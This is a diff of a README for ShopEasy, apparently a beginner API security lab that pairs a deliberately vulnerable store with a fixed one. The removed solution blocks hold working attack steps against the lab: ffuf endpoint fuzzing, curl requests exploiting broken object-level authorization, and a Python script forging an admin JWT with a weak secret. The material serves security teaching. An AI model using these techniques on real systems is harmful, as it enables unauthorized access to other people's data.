@@ -11,7 +11,7 @@ A free, hands-on API security lab for beginners. Two copies of the same store ru
 [![Python 3.11](https://img.shields.io/badge/python-3.11-3776AB?logo=python&logoColor=white)](https://www.python.org/)
 [![Docker Compose](https://img.shields.io/badge/docker-compose-2496ED?logo=docker&logoColor=white)](#quick-start)
 
-[Quick start](#quick-start) · [The attacks](#the-attacks) · [Vulnerable vs fixed](#vulnerable-vs-fixed) · [Step-by-step guide](https://sarathg.me/shopeasy.html)
+[Quick start](#quick-start) · [The attacks](#the-attacks) · [Vulnerable vs fixed](#vulnerable-vs-fixed) · [Walkthroughs](https://sarathg.me/shopeasy.html?utm_source=github&utm_medium=referral&utm_campaign=shopeasy-readme&utm_content=top)
 
 </div>
 
@@ -80,16 +80,18 @@ python app.py
 
 ## The attacks
 
-Try each goal yourself before you open the solution. You need `curl` and Python 3, plus [ffuf](https://github.com/ffuf/ffuf) for the first attack. On Windows, run the commands in WSL or Git Bash.
+Try each goal with only the hint first. When you're stuck, or want to check your answer, the walkthrough explains every step with the expected output.
 
-| # | Goal | Weakness | OWASP API 2023 |
-|:---:|---|---|---|
-| 1 | Find endpoints the store never mentions | Debug and admin routes left open | [API8](https://owasp.org/API-Security/editions/2023/en/0xa8-security-misconfiguration/), [API5](https://owasp.org/API-Security/editions/2023/en/0xa5-broken-function-level-authorization/) |
-| 2 | Read Bob's order while signed in as Alice | No ownership check (BOLA) | [API1](https://owasp.org/API-Security/editions/2023/en/0xa1-broken-object-level-authorization/) |
-| 3 | Read the admin's private messages | User ID taken from the request (BOLA) | [API1](https://owasp.org/API-Security/editions/2023/en/0xa1-broken-object-level-authorization/) |
-| 4 | Turn Alice into an admin and capture the flag | Weak JWT secret, role trusted from the token | [API2](https://owasp.org/API-Security/editions/2023/en/0xa2-broken-authentication/) |
+| # | Goal | Hint | OWASP API 2023 | Walkthrough |
+|:---:|---|---|---|---|
+| 1 | Find endpoints the store never mentions | Developers often forget to remove debug and admin routes. The wordlist in this repository is a good start. | [API8](https://owasp.org/API-Security/editions/2023/en/0xa8-security-misconfiguration/), [API5](https://owasp.org/API-Security/editions/2023/en/0xa5-broken-function-level-authorization/) | [Solution 1](https://sarathg.me/shopeasy.html?utm_source=github&utm_medium=referral&utm_campaign=shopeasy-readme&utm_content=fuzzing#p-fuzzing) |
+| 2 | Read Bob's order while signed in as Alice | Every order has a number, and the API serves one at a time from `/api/orders/<number>`. | [API1](https://owasp.org/API-Security/editions/2023/en/0xa1-broken-object-level-authorization/) | [Solution 2](https://sarathg.me/shopeasy.html?utm_source=github&utm_medium=referral&utm_campaign=shopeasy-readme&utm_content=orders#p-bola-orders) |
+| 3 | Read the admin's private messages | Open the inbox and look at the request your browser sends. Which part should you not be able to choose? | [API1](https://owasp.org/API-Security/editions/2023/en/0xa1-broken-object-level-authorization/) | [Solution 3](https://sarathg.me/shopeasy.html?utm_source=github&utm_medium=referral&utm_campaign=shopeasy-readme&utm_content=messages#p-bola-msgs) |
+| 4 | Turn Alice into an admin and capture the flag | Decode your token. What does it say about you, and how strong is the secret that signs it? | [API2](https://owasp.org/API-Security/editions/2023/en/0xa2-broken-authentication/) | [Solution 4](https://sarathg.me/shopeasy.html?utm_source=github&utm_medium=referral&utm_campaign=shopeasy-readme&utm_content=jwt#p-jwt) |
 
-First, sign in as Alice and keep the token. The solutions below use it.
+You need `curl` and Python 3, plus [ffuf](https://github.com/ffuf/ffuf) for the first attack. On Windows, run the commands in WSL or Git Bash.
+
+Attacks 2 to 4 start from Alice's login token:
 
 ```bash
 TOKEN=$(curl -s http://localhost:5000/api/login \
@@ -98,90 +100,17 @@ TOKEN=$(curl -s http://localhost:5000/api/login \
   | python3 -c "import sys, json; print(json.load(sys.stdin)['token'])")
 ```
 
-<details>
-<summary><b>Solution 1: find hidden endpoints</b></summary>
-
-<br>
-
-Run this from the top folder of the repository, where `api-wordlist.txt` is:
-
-```bash
-ffuf -ic -u http://localhost:5000/api/FUZZ -w api-wordlist.txt -mc 200
-```
-
-Then look at what it found. Neither request needs a login:
-
-```bash
-curl -s http://localhost:5000/api/debug/config   # leaks the JWT secret
-curl -s http://localhost:5000/api/admin/users    # leaks every password
-```
-
-</details>
-
-<details>
-<summary><b>Solution 2: read another customer's order</b></summary>
-
-<br>
-
-Order 3 belongs to Bob. The API checks that you are signed in, but not that the order is yours.
-
-```bash
-curl -s http://localhost:5000/api/orders/3 -H "Authorization: Bearer $TOKEN"
-```
-
-</details>
-
-<details>
-<summary><b>Solution 3: read the admin's messages</b></summary>
-
-<br>
-
-The API trusts the `user_id` in the address instead of the one in your token.
-
-```bash
-curl -s "http://localhost:5000/api/messages?user_id=4" -H "Authorization: Bearer $TOKEN"
-```
-
-</details>
-
-<details>
-<summary><b>Solution 4: forge an admin token</b></summary>
-
-<br>
-
-Attack 1 leaked the signing secret, `secret123`. It is also weak enough to guess with a wordlist. Use it to sign a token that says Alice is an admin:
-
-```bash
-FORGED=$(python3 - <<'PY'
-import base64, hashlib, hmac, json
-
-def b64(data):
-    return base64.urlsafe_b64encode(data).rstrip(b"=").decode()
-
-header = b64(json.dumps({"alg": "HS256", "typ": "JWT"}).encode())
-payload = b64(json.dumps({"user_id": 1, "username": "alice", "role": "admin"}).encode())
-signature = b64(hmac.new(b"secret123", f"{header}.{payload}".encode(), hashlib.sha256).digest())
-print(f"{header}.{payload}.{signature}")
-PY
-)
-curl -s http://localhost:5000/api/admin/secret -H "Authorization: Bearer $FORGED"
-```
-
-</details>
-
-**Now repeat all four on port 5001.** Sign in there for a new token, because each store signs its own.
-
-For a slower walkthrough with explanations and expected output, follow the [step-by-step guide](https://sarathg.me/shopeasy.html).
+**Then repeat all four on port 5001.** Sign in there for a new token, because each store signs its own. [See how the fixed store responds](https://sarathg.me/shopeasy.html?utm_source=github&utm_medium=referral&utm_campaign=shopeasy-readme&utm_content=fixed-store#labs-secure).
 
 ## Vulnerable vs fixed
 
-| Request | Vulnerable (5000) | Fixed (5001) | What changed |
+| Attack | Vulnerable (5000) | Fixed (5001) | What changed |
 |---|---|---|---|
-| `GET /api/debug/config` | `200`, leaks the JWT secret | `404` | Endpoint removed |
-| `GET /api/admin/users`, no login | `200`, with passwords | `401` | Login and admin role required, passwords never returned |
-| `GET /api/orders/3` as Alice | `200`, Bob's order | `403` | Order must belong to the signed-in user |
-| `GET /api/messages?user_id=4` as Alice | `200`, the admin's inbox | `200`, Alice's own inbox | User ID comes from the token only |
-| `GET /api/admin/secret`, token forged with `secret123` | `200`, flag captured | `401` | Different secret, and the role is read from the database |
+| Hidden debug endpoint | Leaks secrets | `404` | Endpoint removed |
+| Admin user list, no login | Returns every account | `401` | Login and admin role required, passwords never returned |
+| Another customer's order | Returns the order | `403` | Order must belong to the signed-in user |
+| Another user's messages | Returns their inbox | Returns only your own | User ID comes from the token only |
+| Forged admin token | Accepted | `401` | Different secret, and the role is read from the database |
 | Many login attempts | Never blocked | `429` after 10 a minute | Login rate limit |
 
 To see the fixes in code, compare the two files from the `shopeasy` folder:
@@ -225,6 +154,6 @@ Use these techniques only on this lab, or on systems you have written permission
 
 ## Author and licence
 
-Built by [Sarath G](https://sarathg.me) for anyone who wants to start learning API security. If you want feedback on your findings, see [an example of a reviewed finding](https://sarathg.me/sample-review/), or [learn with Sarath one to one](https://folio.sarathg.me/).
+Built by [Sarath G](https://sarathg.me/?utm_source=github&utm_medium=referral&utm_campaign=shopeasy-readme&utm_content=author) for anyone who wants to start learning API security. If you want feedback on your findings, see [an example of a reviewed finding](https://sarathg.me/sample-review/?utm_source=github&utm_medium=referral&utm_campaign=shopeasy-readme&utm_content=author), or [learn with Sarath one to one](https://folio.sarathg.me/?utm_source=github&utm_medium=referral&utm_campaign=shopeasy-readme&utm_content=author).
 
 Released under the [MIT License](LICENSE). Icon credits are in [THIRD-PARTY-NOTICES.md](THIRD-PARTY-NOTICES.md).
